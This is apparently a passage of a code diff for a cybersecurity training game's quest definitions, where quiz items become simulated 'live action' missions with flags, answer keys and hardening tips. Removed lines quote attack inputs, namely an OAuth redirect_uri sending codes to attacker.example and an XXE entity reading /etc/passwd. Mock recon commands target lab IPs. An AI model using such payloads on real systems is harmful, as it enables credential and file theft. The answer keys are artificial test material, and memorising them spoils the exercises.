-    'Instead of leaving root or Cloud Admin roles assigned 24/7 (where one stolen laptop compromises everything), mature security teams grant temporary elevated roles only during approved windows. Name this 3-letter model (___ Access).',
-    ['jit', 'just-in-time', 'just in time', 'zsp'],
-    'Just-In-Time (3 letters).', 'status',
-    'Just-In-Time (JIT) elevation shrinks the window of administrative exposure from 365 days/year down to minutes.'),
+  makeQuest(118, 'elite', 'Web & AppSec', 'Live Payment Webhook HMAC Verification',
+    '[⚡ LIVE ACTION] Inspect "/opt/app/stripe_hook.js" ("cat /opt/app/stripe_hook.js") — Stripe-Signature is unchecked! Enforce raw-body timingSafeEqual HMAC verification LIVE via "patch webhook hmac-verify"!',
+    ['fs{patch_webhook_hmac}'],
+    'Step 1: cat /opt/app/stripe_hook.js  |  Step 2: patch webhook hmac-verify', 'patch',
+    'Verify raw-body HMAC signatures with constant-time comparison and replay timestamp windows.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+webhook\\s+hmac-verify$'], actionExample: 'patch webhook hmac-verify' }),
 
-  makeQuest(119, 'elite', 'Future Tech Defense', 'Memory-Safe Systems Programming Language',
-    'CISA and NSA urge teams building new security-critical parsers, proxies, and system tools to eliminate buffer overflows and use-after-free bugs at compile time using which 4-letter memory-safe language?',
-    ['rust'],
-    '4-letter systems language famous for its borrow checker.', 'status',
-    'Memory-safety vulnerabilities cause ~70% of historical high-severity CVEs — adopting Rust and WebAssembly sandboxes kills entire bug classes by design.'),
+  makeQuest(119, 'elite', 'Web & AppSec', 'Live TOCTOU Giftcard Race Condition Lock',
+    '[⚡ LIVE ACTION] In "/opt/app/stripe_hook.js", /redeem-giftcard suffers a concurrent double-spend race! Add atomic conditional row locking LIVE via "patch race atomic-tx"!',
+    ['fs{patch_race_atomic}'],
+    'Execute live command: patch race atomic-tx', 'patch',
+    'Database-level unique constraints or atomic conditional UPDATE ... WHERE used=false prevent double-spend races.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+race\\s+atomic-tx$'], actionExample: 'patch race atomic-tx' }),
 
-  makeQuest(120, 'elite', 'Blue Team Ops', 'Incident Response 6-Phase Standard',
-    'In NIST SP 800-61 incident response (Preparation -> Detection & Analysis -> Containment, Eradication & Recovery -> Post-Incident Activity), which critical phase stops active bleeding BEFORE you wipe/eradicate or recover systems?',
-    ['containment'],
-    '11-letter phase isolating affected hosts before eradication.', 'status',
-    'Immediate containment preserves forensic evidence while halting lateral movement before clean eradication and recovery.'),
+  makeQuest(120, 'elite', 'Blue Team Ops', 'Live Infected Endpoint EDR Network Isolation',
+    '[⚡ LIVE ACTION] EDR sensor on lab-soc-10 flagged active certutil staging! Isolate the host while preserving RAM & EDR telemetry LIVE via "isolate lab-soc-10"!',
+    ['fs{isolated_lab_soc_10}'],
+    'Execute live command: isolate lab-soc-10', 'isolate',
+    'EDR host isolation cuts attacker C2 and lateral spread instantly without destroying volatile memory evidence.',
+    { category: 'Forensics', missionType: 'live-action', actionPatterns: ['^(isolate|patch\\s+edr\\s+isolate)\\s*(lab-soc-10|10\\.10\\.60\\.55)?$'], actionExample: 'isolate lab-soc-10' }),
 
-  /* ==================== BIG ARENA EXPANSION: ORIGINAL VIRTUAL CYBER-RANGE BOXES (121 - 135) ==================== */
-  makeQuest(121, 'easy', 'Cyber Range // lab-vault-01', 'Box #1 Stage 1: Service & Path Enumeration',
-    'Cyber-Range Target [lab-vault-01.fs.local]: Run "scan lab-vault-01" to enumerate open services and uncover the hidden backup directory accidentally listed in robots.txt. Submit the disallowed backup filename.',
+  /* ==================== CYBER-RANGE VIRTUAL BOXES CHAIN (121 - 135) ==================== */
+  makeQuest(121, 'easy', 'Cyber Range // lab-vault-01', 'Box #1 Stage 1: Nmap + Dirb + Robots Recon',
+    '[WEB RECON] Target [10.10.14.11 // lab-vault-01]: Run "nmap 10.10.14.11" -> "dirb 10.10.14.11" -> "curl http://10.10.14.11/robots.txt" to uncover the disallowed backup filename!',
     ['lab_vault_env.bak', '/backup/lab_vault_env.bak'],
-    'Run: scan lab-vault-01 — check the robots.txt disallow entry.', 'scan',
-    'Never list sensitive backup paths in robots.txt; attackers read robots.txt first during passive reconnaissance.'),
+    'Chain: nmap 10.10.14.11 -> curl http://10.10.14.11/robots.txt', 'nmap',
+    'Never list sensitive backup paths in robots.txt; reconnaissance tools inspect robots.txt first.',
+    { category: 'Web' }),
 
-  makeQuest(122, 'easy', 'Cyber Range // lab-vault-01', 'Box #1 Stage 2: Leaked Backup Artifact Extraction',
-    `Cyber-Range Target [lab-vault-01.fs.local]: Inspect the exposed backup file using "cat lab_vault_env.bak" and decode the Base64 token "${b64('FS{VAULT_FOOTHOLD_01}')}" to capture the user flag.`,
+  makeQuest(122, 'easy', 'Cyber Range // lab-vault-01', 'Box #1 Stage 2: Live Curl Backup Extraction',
+    '[WEB RECON] Fetch the exposed backup live via "curl http://10.10.14.11/backup/lab_vault_env.bak" and decode VAULT_FOOTHOLD_B64 using "b64dec" to capture the user flag!',
     ['fs{vault_foothold_01}', 'vault_foothold_01'],
-    'Run: cat lab_vault_env.bak -> b64dec <token>', 'b64dec',
-    'Backup files (.bak, .old, .swp) left inside webroots bypass server-side execution and download raw secrets as plain text.'),
+    'Chain: curl http://10.10.14.11/backup/lab_vault_env.bak -> b64dec <token>', 'curl',
+    'Backup files (.bak/.old/.swp) left inside webroots download raw secrets as plaintext.',
+    { category: 'Web' }),
 
-  makeQuest(123, 'easy', 'Cyber Range // lab-vault-01', 'Box #1 Stage 3: Secret File Permission Remediation',
-    'Cyber-Range Target [lab-vault-01.fs.local]: Remediation Audit — Before sealing this box, what strict 3-digit Linux chmod mode locks an application .env file so ONLY the service owner can read it (r--------)?',
-    ['400', '0400'],
-    'Test with built-in tool: chmod 400 (read-only for owner).', 'chmod',
-    'Moving secrets outside the webroot and enforcing chmod 400/600 prevents accidental disclosure and non-owner reads.'),
+  makeQuest(123, 'easy', 'Cyber Range // lab-vault-01', 'Box #1 Stage 3: Live .env Permission Seal (chmod 400)',
+    '[⚡ LIVE ACTION] Inspect "ls -la ~" — your local ".env" file is mode 0644! Seal it strictly to owner read-only (r--------) LIVE via "chmod 400 ~/.env"!',
+    ['fs{env_locked_400}'],
+    'Execute live command: chmod 400 ~/.env', 'chmod',
+    'Moving secrets outside webroot and locking them with chmod 400 prevents accidental disclosure.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^chmod\\s+0?400\\s+(~|\\$home|/home/analyst)?/?\\.env$'], actionExample: 'chmod 400 ~/.env' }),
 
-  makeQuest(124, 'normal', 'Cyber Range // lab-api-02', 'Box #2 Stage 1: Exposed API Schema Recon',
-    'Cyber-Range Target [lab-api-02.fs.local]: Run "scan lab-api-02" and inspect "cat lab_api_swagger.json". Which unauthenticated internal endpoint exposes billing invoice records?',
-    ['/api/v1/internal/invoices', 'api/v1/internal/invoices'],
-    'Run: scan lab-api-02 -> cat lab_api_swagger.json', 'scan',
-    'Disable public Swagger/OpenAPI docs in production or put them behind authenticated internal VPN access.'),
+  makeQuest(124, 'normal', 'Cyber Range // lab-api-03', 'Box #2 Stage 1: Live Swagger API Enumeration',
+    '[WEB RECON] Target [10.10.20.22 // lab-api-03]: Run "dirb 10.10.20.22" then "curl http://10.10.20.22/swagger.json" to uncover the exposed internal API flag!',
+    ['fs{swagger_leak_2022}', '/api/v1/internal/invoices'],
+    'Chain: dirb 10.10.20.22 -> curl http://10.10.20.22/swagger.json', 'curl',
+    'Disable public Swagger/OpenAPI documentation in production or require internal VPN authentication.',
+    { category: 'Web' }),
 
-  makeQuest(125, 'normal', 'Cyber Range // lab-api-02', 'Box #2 Stage 2: BOLA / IDOR Trace Analysis',
-    `Cyber-Range Target [lab-api-02.fs.local]: Inspect "cat lab_api_trace.http" — a user with ID 1042 queried invoice #1001 and received hex-tagged response "${hex('FS{API_BOLA_PATCHED}')}". Decode the hex flag.`,
+  makeQuest(125, 'normal', 'Cyber Range // lab-api-03', 'Box #2 Stage 2: Live BOLA / IDOR Header Extraction',
+    '[WEB RECON] Probe "curl -i http://10.10.20.22/api/v1/internal/invoices?id=1001" — inspect the response header X-BOLA-Artifact-Hex and decode it with "hex2txt"!',
     ['fs{api_bola_patched}', 'api_bola_patched'],
-    'Run: cat lab_api_trace.http -> hex2txt <hex>', 'hex2txt',
-    'Broken Object Level Authorization (OWASP API1) is stopped by enforcing server-side ownership checks (WHERE id=? AND owner_id=session.uid).'),
+    'Chain: curl -i http://10.10.20.22/api/v1/internal/invoices?id=1001 -> hex2txt <hex>', 'curl',
+    'Broken Object Level Authorization (OWASP API1) requires strict server-side tenant ownership checks.',
+    { category: 'Web' }),
 
-  makeQuest(126, 'normal', 'Cyber Range // lab-api-02', 'Box #2 Stage 3: JWT Audience Claim Pinning',
-    'Cyber-Range Target [lab-api-02.fs.local]: Remediation — Which standard 3-letter JWT claim must an API microservice verify alongside signature & exp so tokens issued for a different app cannot be replayed against billing?',
-    ['aud', 'audience'],
-    '3-letter RFC 7519 claim standing for Audience.', 'jwtdec',
-    'Always validate iss, aud, exp, and pinned algorithms (RS256/EdDSA) to prevent cross-service JWT token confusion.'),
+  makeQuest(126, 'normal', 'Cyber Range // lab-api-03', 'Box #2 Stage 3: Live JWT Audience Claim Pinning',
+    '[⚡ LIVE ACTION] Prevent cross-service JWT token replay against lab-api-03 by enforcing audience claim validation LIVE via "patch jwt check-aud"!',
+    ['fs{patch_jwt_aud}'],
+    'Execute live command: patch jwt check-aud', 'patch',
+    'Always validate iss, aud, exp, and pinned cryptographic algorithms on every microservice.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+jwt\\s+check-aud$'], actionExample: 'patch jwt check-aud' }),
 
-  makeQuest(127, 'normal', 'Cyber Range // lab-cloud-03', 'Box #3 Stage 1: Cloud IAM Over-Permission Audit',
-    'Cyber-Range Target [lab-cloud-03.fs.local]: Run "scan lab-cloud-03" and inspect "cat lab_cloud_iam.json". Which overly permissive wildcard action + resource pattern grants full bucket exfiltration risk?',
-    ['s3:*', 's3:getobject', '*'],
-    'Run: cat lab_cloud_iam.json and inspect the Action field.', 'cat',
-    'Replace wildcard IAM permissions like s3:* on Resource:* with explicit least-privilege bucket/prefix ARNs.'),
+  makeQuest(127, 'normal', 'Cyber Range // lab-cloud-05', 'Box #3 Stage 1: Cloud IAM Wildcard Policy Audit',
+    '[FORENSICS LAB] Inspect "cat lab_cloud_iam.json" — find the overly permissive wildcard Action & extract its AuditFlag!',
+    ['fs{iam_wildcard_s3}', 's3:*'],
+    'Run: cat lab_cloud_iam.json', 'cat',
+    'Replace wildcard IAM permissions like s3:* on Resource:* with explicit least-privilege bucket ARNs.',
+    { category: 'Forensics' }),
 
-  makeQuest(128, 'hard', 'Cyber Range // lab-cloud-03', 'Box #3 Stage 2: Cloud Metadata SSRF Hardening',
-    'Cyber-Range Target [lab-cloud-03.fs.local]: An SSRF flaw tries to fetch 169.254.169.254/latest/meta-data/ without custom headers. Enforcing which AWS Instance Metadata Service version requires a session PUT token and blocks simple GET SSRF?',
-    ['imdsv2', 'v2'],
-    '6-character name: IMDS + version 2.', 'status',
-    'Enforcing IMDSv2 (HttpTokens=required) with hop-limit=1 eliminates classic single-GET SSRF credential theft in cloud VMs.'),
+  makeQuest(128, 'hard', 'Cyber Range // lab-cloud-05', 'Box #3 Stage 2: Live SSRF IP Pinning Defense',
+    '[⚡ LIVE ACTION] Defeat DNS-rebinding SSRF bypasses (TTL=0 switching to 127.0.0.1) by resolving once and pinning the verified public IP LIVE via "patch ssrf pin-ip"!',
+    ['fs{patch_ssrf_pinip}'],
+    'Execute live command: patch ssrf pin-ip', 'patch',
+    'Pinning the validated public IP in the outbound socket and blocking RFC1918/loopback CIDRs defeats DNS rebinding.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+ssrf\\s+pin-ip$'], actionExample: 'patch ssrf pin-ip' }),
 
-  makeQuest(129, 'hard', 'Cyber Range // lab-cloud-03', 'Box #3 Stage 3: XOR Cloud Keystream Extraction',
-    `Cyber-Range Target [lab-cloud-03.fs.local]: Recovered obfuscated IAM recovery token XORed with single byte 0x3C -> "${xorHex('FS{CLOUD_ZERO_TRUST}', 0x3c)}". Decrypt using built-in "xor" tool.`,
+  makeQuest(129, 'hard', 'Cyber Range // lab-cloud-05', 'Box #3 Stage 3: XOR Cloud Recovery Keystream',
+    `[CRYPTO LAB] Decrypt lab-cloud-05's XORed IAM recovery artifact (key 0x3C): "${xorHex('FS{CLOUD_ZERO_TRUST}', 0x3c)}" via "xor 0x3c <hex>"!`,
     ['fs{cloud_zero_trust}', 'cloud_zero_trust'],
     'Run: xor 0x3c <hex bytes>', 'xor',
-    'Single-byte XOR is trivially reversible; store cloud recovery secrets inside hardware-backed KMS/HSM envelopes only.'),
+    'Store cloud recovery secrets strictly inside hardware-backed KMS/HSM envelopes, never XOR blobs.',
+    { category: 'Crypto' }),
 
-  makeQuest(130, 'hard', 'Cyber Range // lab-k8s-04', 'Box #4 Stage 1: Container Escape Manifest Audit',
-    'Cyber-Range Target [lab-k8s-04.fs.local]: Run "scan lab-k8s-04" and read "cat lab_k8s_pod.yaml". Which boolean securityContext field allows the container full root capabilities and host device access?',
-    ['privileged', 'privileged: true'],
-    'Run: cat lab_k8s_pod.yaml and look under securityContext.', 'cat',
-    'Running Kubernetes pods with privileged:true allows trivial container-to-node escapes; enforce Pod Security Standards (Restricted).'),
+  makeQuest(130, 'hard', 'Cyber Range // lab-k8s-07', 'Box #4 Stage 1: Live Privileged Pod Remediation',
+    '[⚡ LIVE ACTION] Inspect "/opt/app/k8s-pod.yaml" ("cat /opt/app/k8s-pod.yaml") — privileged:true grants host root! Disable it LIVE via "patch k8s privileged=false"!',
+    ['fs{patch_k8s_nopriv}'],
+    'Step 1: cat /opt/app/k8s-pod.yaml  |  Step 2: patch k8s privileged=false', 'patch',
+    'Enforce Kubernetes Pod Security Standards (Restricted) and forbid privileged containers.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+k8s\\s+privileged=false$'], actionExample: 'patch k8s privileged=false' }),
 
-  makeQuest(131, 'hard', 'Cyber Range // lab-k8s-04', 'Box #4 Stage 2: Host Filesystem Volume Exposure',
-    'Cyber-Range Target [lab-k8s-04.fs.local]: Inside "lab_k8s_pod.yaml", which Kubernetes volume type mounts the underlying worker node\'s root filesystem ("/") directly into the container?',
-    ['hostpath', 'hostpath:'],
-    '8-letter camelCase Kubernetes volume key (host____).', 'cat',
-    'Block hostPath mounts via OPA Gatekeeper / Kyverno admission policies so compromised pods cannot read node /etc or kubelet keys.'),
+  makeQuest(131, 'hard', 'Cyber Range // lab-k8s-07', 'Box #4 Stage 2: Live HostPath Volume Removal',
+    '[⚡ LIVE ACTION] Inside "/opt/app/k8s-pod.yaml", hostPath: "/" mounts the node filesystem! Remove hostPath LIVE via "patch k8s drop-hostpath"!',
+    ['fs{patch_k8s_nohostpath}'],
+    'Execute live command: patch k8s drop-hostpath', 'patch',
+    'Block hostPath mounts via admission policies so pods cannot read node /etc or kubelet keys.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+k8s\\s+drop-hostpath$'], actionExample: 'patch k8s drop-hostpath' }),
 
-  makeQuest(132, 'hard', 'Cyber Range // lab-k8s-04', 'Box #4 Stage 3: Immutable Container Rootfs Flag',
-    'Cyber-Range Target [lab-k8s-04.fs.local]: Which Kubernetes securityContext boolean prevents attackers from dropping webshells or modifying binaries inside a running container filesystem?',
-    ['readonlyrootfilesystem', 'readonlyrootfilesystem: true'],
-    'CamelCase flag combining readOnly + Root + Filesystem.', 'status',
-    'Setting readOnlyRootFilesystem:true + allowPrivilegeEscalation:false + runAsNonRoot:true breaks most post-exploitation droppers.'),
+  makeQuest(132, 'hard', 'Cyber Range // lab-k8s-07', 'Box #4 Stage 3: Live Immutable RootFS Lock',
+    '[⚡ LIVE ACTION] Stop post-exploitation droppers inside lab-k8s-07 by enforcing readOnlyRootFilesystem LIVE via "patch k8s readonly-rootfs"!',
+    ['fs{patch_k8s_rofs}'],
+    'Execute live command: patch k8s readonly-rootfs', 'patch',
+    'readOnlyRootFilesystem:true + runAsNonRoot:true breaks in-container webshell staging.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+k8s\\s+readonly-rootfs$'], actionExample: 'patch k8s readonly-rootfs' }),
 
-  makeQuest(133, 'elite', 'Cyber Range // lab-soc-05', 'Box #5 Stage 1: EDR Living-off-the-Land Hunt',
-    'Cyber-Range Target [lab-soc-05.fs.local]: Run "scan lab-soc-05" and inspect "cat lab_soc_edr.log". Which native Windows binary abused to download a remote payload represents a classic LOLBin alert?',
-    ['certutil', 'certutil.exe'],
-    'Run: cat lab_soc_edr.log — check the suspicious parent-child process.', 'cat',
-    'Monitoring LOLBins (certutil, bitsadmin, mshta, curl/wget spawned by web workers) catches fileless staging before encryption begins.'),
+  makeQuest(133, 'elite', 'Cyber Range // lab-soc-10', 'Box #5 Stage 1: EDR LOLBin Process Tree Hunt',
+    '[FORENSICS LAB] Inspect "cat lab_soc_edr.log" — identify the abused Windows LOLBin spawned by w3wp.exe and capture its FS{...} tag!',
+    ['fs{lolbin_certutil}', 'certutil', 'certutil.exe'],
+    'Run: cat lab_soc_edr.log', 'cat',
+    'Monitoring LOLBins (certutil, mshta, curl/wget spawned by web servers) catches fileless staging early.',
+    { category: 'Forensics' }),
 
-  makeQuest(134, 'elite', 'Cyber Range // lab-soc-05', 'Box #5 Stage 2: Multi-Layer Exfil Artifact Unwrap',
-    `Cyber-Range Target [lab-soc-05.fs.local]: The EDR log captured a reversed Base64-in-Hex exfil beacon: "${hex(rev(b64('FS{SOC_APEX_HUNT}')))}". Chain hex2txt -> rev -> b64dec to extract the flag!`,
+  makeQuest(134, 'elite', 'Cyber Range // lab-soc-10', 'Box #5 Stage 2: Triple-Layer EDR Exfil Unwrap',
+    '[CRYPTO/DFIR LAB] From "cat lab_soc_edr.log", extract exfil_dns_hex and chain 3 offline tools: hex2txt -> rev -> b64dec to capture the flag!',
     ['fs{soc_apex_hunt}', 'soc_apex_hunt'],
-    'Chain 3 built-in tools: hex2txt <hex> -> rev <out> -> b64dec <out>', 'hex2txt',
-    'Real adversaries layer trivial encodings to evade regex SIEM alerts; analysts chain CLI transforms cleanly without leaking data to external sites.'),
+    'Chain: cat lab_soc_edr.log -> hex2txt <hex> -> rev <out> -> b64dec <out>', 'hex2txt',
+    'Chaining CLI decoders offline keeps live incident indicators completely private.',
+    { category: 'Crypto' }),
 
-  makeQuest(135, 'elite', 'Cyber Range // lab-soc-05', 'Box #5 Stage 3: Active Lateral Movement Containment',
-    'Cyber-Range Target [lab-soc-05.fs.local]: After confirming host compromise via EDR telemetry, what immediate network-level action isolates the infected endpoint while keeping the EDR management channel alive for forensic triage?',
-    ['host isolation', 'network isolation', 'edr isolation', 'quarantine', 'isolate'],
-    'Two words: Host _________ (or quarantine).', 'status',
-    'EDR host isolation cuts attacker C2 and lateral SMB/SSH spread instantly without rebooting volatile RAM evidence.'),
+  makeQuest(135, 'elite', 'Cyber Range // lab-soc-10', 'Box #5 Stage 3: TLS Cert Cross-Host Attribution',
+    '[OSINT/DFIR LAB] Inspect the shared rogue TLS certificate on lab-soc-10 using "tls-cert lab-soc-10.fs.local" to link all 5 incidents and capture the FS{...} attribution flag!',
+    ['fs{tls_pivot_77}'],
+    'Run: tls-cert lab-soc-10.fs.local', 'tls-cert',
+    'Correlating passive TLS SANs and cert fingerprints links adversary infrastructure ethically.',
+    { category: 'OSINT' }),
 
-  /* ==================== BIG ARENA EXPANSION: ORIGINAL BUG-BOUNTY TRIAGE OPS (136 - 150) ==================== */
-  makeQuest(136, 'easy', 'Bounty Triage Ops', 'Bounty #01: Recognizing IDOR vs Intended Access',
-    'Bounty Report #B-01: A researcher changes "/profile?user=500" to "/profile?user=501" and views another customer\'s private tax ID & address without authorization. What 4-letter vulnerability acronym classifies this report?',
-    ['idor', 'bola'],
-    'Insecure Direct Object Reference (4 letters, or OWASP BOLA).', 'bounties',
-    'Always verify object ownership server-side from the authenticated session token, never trusting client-supplied IDs.'),
+  /* ==================== 50 HANDS-ON BUG BOUNTY & CODEC LAB OPS (136 - 200) ==================== */
+  makeQuest(136, 'easy', 'Bounty Triage Ops', 'Bounty #01: Live API Ownership Check Patch (IDOR)',
+    '[⚡ LIVE ACTION] Bounty #B-01 proved tenant 1042 can view invoice #1001. Enforce server-side ownership checks LIVE via "patch api check-owner"!',
+    ['fs{patch_api_owner}'],
+    'Execute live command: patch api check-owner', 'patch',
+    'Verify object ownership from the authenticated session token on every single API read/write.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+api\\s+check-owner$'], actionExample: 'patch api check-owner' }),
 
-  makeQuest(137, 'easy', 'Bounty Triage Ops', 'Bounty #02: OAuth Open Redirect Token Theft',
-    'Bounty Report #B-02: An OAuth login flow accepts any domain in "?redirect_uri=https://attacker.example" and sends the authorization code there. What strict allowlist control fixes this flaw?',
-    ['exact match', 'allowlist', 'whitelist', 'strict allowlist', 'exact redirect_uri'],
-    'Enforce an _____ match allowlist of registered callback URIs.', 'bounties',
-    'OAuth providers must enforce exact string matching on registered redirect_uri values and require PKCE (S256).'),
+  makeQuest(137, 'easy', 'Bounty Triage Ops', 'Bounty #02: Live OAuth Exact Redirect Allowlist',
+    '[⚡ LIVE ACTION] Bounty #B-02 demonstrated OAuth authorization-code theft via unvalidated redirect_uri. Enforce exact callback allowlisting LIVE via "patch oauth exact-redirect"!',
+    ['fs{patch_oauth_redir}'],
+    'Execute live command: patch oauth exact-redirect', 'patch',
+    'OAuth providers must enforce exact string matching on registered redirect_uri values plus PKCE.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+oauth\\s+exact-redirect$'], actionExample: 'patch oauth exact-redirect' }),
 
-  makeQuest(138, 'normal', 'Bounty Triage Ops', 'Bounty #03: Dangling CNAME Subdomain Takeover',
-    'Bounty Report #B-03: "promo.company.example" has a DNS CNAME pointing to a deleted cloud hosting app, letting anyone claim that cloud app and serve phishing under company.example. Name this 2-word vulnerability.',
-    ['subdomain takeover'],
-    'Two words: Subdomain ________.', 'bounties',
-    'Always remove DNS CNAME/A records BEFORE decommissioning external SaaS, GitHub Pages, or cloud storage buckets.'),
+  makeQuest(138, 'normal', 'Bounty Triage Ops', 'Bounty #03: Live Dangling CNAME Subdomain Recon',
+    '[OSINT/WEB LAB] Query "dig promo.company.fs.local" to uncover the dangling cloud CNAME takeover record and capture its AUDIT_FLAG!',
+    ['fs{dangling_cname_8821}'],
+    'Run: dig promo.company.fs.local', 'dig',
+    'Always delete DNS CNAME/A records BEFORE decommissioning external SaaS or cloud apps.',
+    { category: 'OSINT' }),
 
-  makeQuest(139, 'normal', 'Bounty Triage Ops', 'Bounty #04: GraphQL Schema Exposure Triage',
-    'Bounty Report #B-04: Sending "{ __schema { types { name } } }" to /graphql in production dumps every internal mutation and hidden admin query. What GraphQL feature must be disabled in production?',
-    ['introspection', 'graphql introspection'],
-    '13-letter GraphQL schema discovery feature.', 'bounties',
-    'Disable GraphQL introspection, enforce query depth/cost limits, and apply field-level authorization resolvers.'),
+  makeQuest(139, 'normal', 'Bounty Triage Ops', 'Bounty #04: Live GraphQL Introspection Recon & Lock',
+    '[⚡ LIVE ACTION] Probe "curl http://10.10.50.90/graphql" — schema introspection exposes InternalAdminReset! Disable introspection in production LIVE via "patch graphql introspection=off"!',
+    ['fs{gql_introspect_90}', 'fs{patch_gql_nointro}'],
+    'Step 1: curl http://10.10.50.90/graphql  |  Step 2: patch graphql introspection=off', 'patch',
+    'Disable GraphQL introspection and enforce depth/cost limits plus field-level auth resolvers.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+graphql\\s+introspection=off$'], actionExample: 'patch graphql introspection=off' }),
 
-  makeQuest(140, 'normal', 'Bounty Triage Ops', 'Bounty #05: Client-Side JS Secret Exposure',
-    'Bounty Report #B-05: Automated triage spotted a live cloud storage secret key embedded inside "/static/app.bundle.js". What is the FIRST mandatory incident action BEFORE pushing a code cleanup commit?',
-    ['revoke', 'rotate', 'revoke and rotate', 'rotate key', 'revoke key'],
-    '6-letter word: Immediately ______ / rotate the exposed key.', 'bounties',
-    'Git history and CDN caches preserve leaked keys forever — always revoke and rotate credentials first, then remove from code & move server-side.'),
+  makeQuest(140, 'normal', 'Bounty Triage Ops', 'Bounty #05: Live JS Bundle Key Leak & Rotation',
+    '[⚡ LIVE ACTION] Probe "curl http://10.10.50.90/static/app.bundle.js" — a live storage secret leaked into frontend JS! Revoke & rotate the key FIRST LIVE via "patch git rotate-key"!',
+    ['fs{js_bundle_key_9042}', 'fs{patch_rotate_key}'],
+    'Step 1: curl http://10.10.50.90/static/app.bundle.js  |  Step 2: patch git rotate-key', 'patch',
+    'Always revoke and rotate leaked keys BEFORE scrubbing Git/CDN caches.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+git\\s+rotate-key$'], actionExample: 'patch git rotate-key' }),
 
-  makeQuest(141, 'normal', 'Bounty Triage Ops', 'Bounty #06: Web Cache Poisoning Header Audit',
-    'Bounty Report #B-06: A CDN caches a page keyed only by URL path, while the backend reflects unkeyed header "X-Forwarded-Host" into a <script src> tag, poisoning every visitor. What is this 3-word attack class?',
-    ['web cache poisoning', 'cache poisoning'],
-    'Three words: Web _____ Poisoning.', 'bounties',
-    'Ignore unkeyed forwarding headers in HTML link generation or include them explicitly in the CDN cache key.'),
+  makeQuest(141, 'normal', 'Bounty Triage Ops', 'Bounty #06: Live Web Cache Poisoning Header Audit',
+    '[WEB RECON] Probe "curl -i http://10.10.35.60/" — spot the unkeyed X-Forwarded-Host reflection poisoning CDN responses and capture X-Cache-Flag!',
+    ['fs{cache_poison_xfh}'],
+    'Run: curl -i http://10.10.35.60/', 'curl',
+    'Ignore unkeyed forwarding headers in HTML link generation or include them explicitly in CDN cache keys.',
+    { category: 'Web' }),
 
-  makeQuest(142, 'normal', 'Bounty Triage Ops', 'Bounty #07: Race Condition (TOCTOU) Double-Spend',
-    'Bounty Report #B-07: Sending 20 concurrent HTTP/2 POST requests to "/redeem-giftcard" succeeds 6 times before the database updates "used=true". What database locking / concurrency control stops this TOCTOU race?',
-    ['atomic transaction', 'row lock', 'select for update', 'unique constraint', 'transaction', 'optimistic locking', 'mutex'],
-    'Use an ______ transaction / SELECT FOR UPDATE row lock / unique constraint.', 'bounties',
-    'Prevent financial race conditions with database-level unique constraints or atomic conditional UPDATE ... WHERE used=false.'),
+  makeQuest(142, 'normal', 'Bounty Triage Ops', 'Bounty #07: Live CVSS v3.1 High-Severity Triage',
+    '[BOUNTY LOGIC] Score a Race Condition financial double-spend using "cvss AV:N/AC:H/PR:L/UI:N/S:U/C:N/I:H/A:N" and submit the exact numeric Base Score!',
+    ['5.3', '5.3 medium'],
+    'Run: cvss AV:N/AC:H/PR:L/UI:N/S:U/C:N/I:H/A:N', 'cvss',
+    'Calculating exact CVSS v3.1 vectors aligns bounty rewards and remediation SLAs objectively.',
+    { category: 'Web' }),
 
-  makeQuest(143, 'normal', 'Bounty Triage Ops', 'Bounty #08: Dangerous CORS Reflection Combo',
-    'Bounty Report #B-08: An authenticated banking API reflects any attacker "Origin" header into "Access-Control-Allow-Origin" AND also returns which boolean CORS header that allows cross-origin cookie theft?',
-    ['access-control-allow-credentials', 'allow-credentials', 'credentials'],
-    'Full header: Access-Control-Allow-___________: true', 'bounties',
-    'Never reflect untrusted Origin headers when Access-Control-Allow-Credentials: true is enabled; compare against an exact allowlist.'),
+  makeQuest(143, 'normal', 'Bounty Triage Ops', 'Bounty #08: Live CORS Header Flag Extraction',
+    '[WEB RECON] Probe "curl -i http://10.10.50.90/api/me" and extract the exact X-CORS-Audit FS{...} flag showing cross-origin credential reflection!',
+    ['fs{cors_reflect_creds}'],
+    'Run: curl -i http://10.10.50.90/api/me', 'curl',
+    'Comparing Origin against a strict static allowlist prevents cross-origin session theft.',
+    { category: 'Web' }),
 
-  makeQuest(144, 'hard', 'Bounty Triage Ops', 'Bounty #09: Mass Assignment Privilege Escalation',
-    'Bounty Report #B-09: Updating profile settings via PUT /api/user accepts extra JSON field {"role":"admin"} and binds it directly to the ORM model. Name this 2-word OWASP API vulnerability.',
-    ['mass assignment', 'bopla'],
-    'Two words: ____ Assignment (OWASP API3 BOPLA).', 'bounties',
-    'Use strict allowlisted DTO schemas (e.g., Zod/Pydantic) on every API write endpoint instead of binding raw request bodies to models.'),
+  makeQuest(144, 'hard', 'Bounty Triage Ops', 'Bounty #09: Live Mass Assignment DTO Projection Patch',
+    '[⚡ LIVE ACTION] Probe "curl http://10.10.20.22/api/public/comments" — raw DB models leak passwordHash & allow role mass assignment! Enforce strict DTO schemas LIVE via "patch api dto-projection"!',
+    ['fs{api3_excess_data}', 'fs{patch_api_dto}'],
+    'Step 1: curl http://10.10.20.22/api/public/comments  |  Step 2: patch api dto-projection', 'patch',
+    'Strict allowlisted DTO schemas stop both Mass Assignment and Excessive Data Exposure (OWASP API3).',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+api\\s+dto-projection$'], actionExample: 'patch api dto-projection' }),
 
-  makeQuest(145, 'hard', 'Bounty Triage Ops', 'Bounty #10: XML External Entity (XXE) Remediation',
-    'Bounty Report #B-10: An invoice XML parser resolves "<!ENTITY xxe SYSTEM \'file:///etc/passwd\'>". What 3-letter XML feature must be disabled in the parser configuration to kill XXE completely?',
-    ['dtd', 'dtds', 'external entities', 'doctype'],
-    '3-letter acronym for Document Type Definition.', 'bounties',
